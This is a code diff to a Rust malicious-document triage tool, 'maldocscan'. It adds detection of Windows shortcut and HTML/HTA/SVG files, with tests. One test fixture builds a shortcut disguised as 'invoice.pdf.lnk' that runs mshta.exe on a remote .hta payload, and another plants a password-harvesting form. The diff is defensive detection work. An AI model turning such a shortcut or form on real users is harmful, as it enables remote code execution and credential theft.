@@ -14,7 +14,9 @@ use walkdir::WalkDir;
 mod cfb;
 mod document;
 mod filters;
+mod html;
 mod keywords;
+mod lnk;
 mod mime;
 mod objects;
 mod ole;
@@ -161,7 +163,7 @@ struct Triage {
 struct Report {
     generated_utc: String,
     metadata: FileMetadata,
-    /// What kind of file it is: `pdf`, `rtf`, `ooxml`, `ole`, `onenote` or `mime`.
+    /// What kind of file it is: `pdf`, `rtf`, `ooxml`, `ole`, `onenote`, `mime`, `lnk` or `html`.
     #[serde(default = "pdf")]
     file_type: String,
     /// What was found in a PDF.
@@ -296,7 +298,8 @@ impl Report {
 const DOCUMENT_ENDINGS: &[&str] = &[
     "pdf", "rtf", "docx", "docm", "dotx", "dotm", "xlsx", "xlsm", "xltx", "xltm", "xlam", "xlsb",
     "pptx", "pptm", "potx", "potm", "ppsx", "ppsm", "ppam", "sldx", "sldm", "doc", "dot", "xls",
-    "xlt", "xla", "xlm", "ppt", "pot", "pps", "ppa", "msg", "one", "eml", "mht", "mhtml",
+    "xlt", "xla", "xlm", "ppt", "pot", "pps", "ppa", "msg", "one", "eml", "mht", "mhtml", "lnk",
+    "htm", "html", "hta", "svg",
 ];
 
 /// The kinds of files that are read.
@@ -312,6 +315,10 @@ enum FileKind {
     OneNote,
     /// An email message or MHTML document.
     Mime,
+    /// A Windows shortcut.
+    Lnk,
+    /// An HTML page, HTML application or SVG picture.
+    Html,
     /// A kind of file that is known but not read.
     Other(&'static str),
 }
@@ -338,8 +345,12 @@ fn file_kind(path: &Path, data: &[u8]) -> FileKind {
         FileKind::Ole
     } else if data.starts_with(&onenote::MAGIC) {
         FileKind::OneNote
+    } else if data.starts_with(&lnk::MAGIC) {
+        FileKind::Lnk
     } else if mime::is_message(data) {
         FileKind::Mime
+    } else if html::is_page(data) {
+        FileKind::Html
     } else {
         // A file that is named as another kind of document and has no mark of a PDF is not one
         let ending = path
@@ -393,7 +404,7 @@ struct BatchReport {
 #[command(
     name = "maldocscan",
     version,
-    about = "Static triage tool for malicious documents: PDF, RTF, Office, email, MHTML and OneNote files"
+    about = "Static triage tool for malicious documents: PDF, RTF, Office, email, OneNote, shortcut and HTML files"
 )]
 struct Cli {
     /// Path to the suspect file
@@ -1427,6 +1438,18 @@ fn analyze_file(pdf_path: &Path, out_dir: &Path) -> Analysis {
             let triage = score_document(&document);
             ("mime", None, Some(document), triage)
         }
+        FileKind::Lnk => {
+            let mut document = lnk::examine(&data);
+            find_urls(&mut document);
+            let triage = score_document(&document);
+            ("lnk", None, Some(document), triage)
+        }
+        FileKind::Html => {
+            let mut document = html::examine(&data);
+            find_urls(&mut document);
+            let triage = score_document(&document);
+            ("html", None, Some(document), triage)
+        }
         FileKind::Other(why) => return Err(why.to_string()),
     };
 
@@ -2003,6 +2026,27 @@ mod tests {
         assert_eq!(document.indicators[0].id, "risky_pdf");
         assert_eq!(document.embedded[0].name, "a.pdf");
         assert_eq!(document.embedded[0].kind, "PDF");
+
+        // A shortcut and a page, told by their content
+        let link = folder.join("invoice.pdf.lnk");
+        fs::write(
+            &link,
+            lnk::samples::shortcut(
+                "C:\\Windows\\System32\\mshta.exe",
+                "http://198.51.100.7/a.hta",
+                "",
+                1,
+            ),
+        )
+        .unwrap();
+        let (report, _, _) = analyze_file(&link, &folder).unwrap();
+        assert_eq!(report.file_type, "lnk");
+        assert_eq!(report.triage.severity, "high");
+        let page = folder.join("scan.doc");
+        fs::write(&page, "<html><form><input type=\"password\"></form></html>").unwrap();
+        let (report, _, _) = analyze_file(&page, &folder).unwrap();
+        assert_eq!(report.file_type, "html");
+        assert_eq!(report.document.unwrap().indicators[0].id, "credential_form");
 
         // A file that is named as a document and is none is refused
         let other = folder.join("notes.doc");
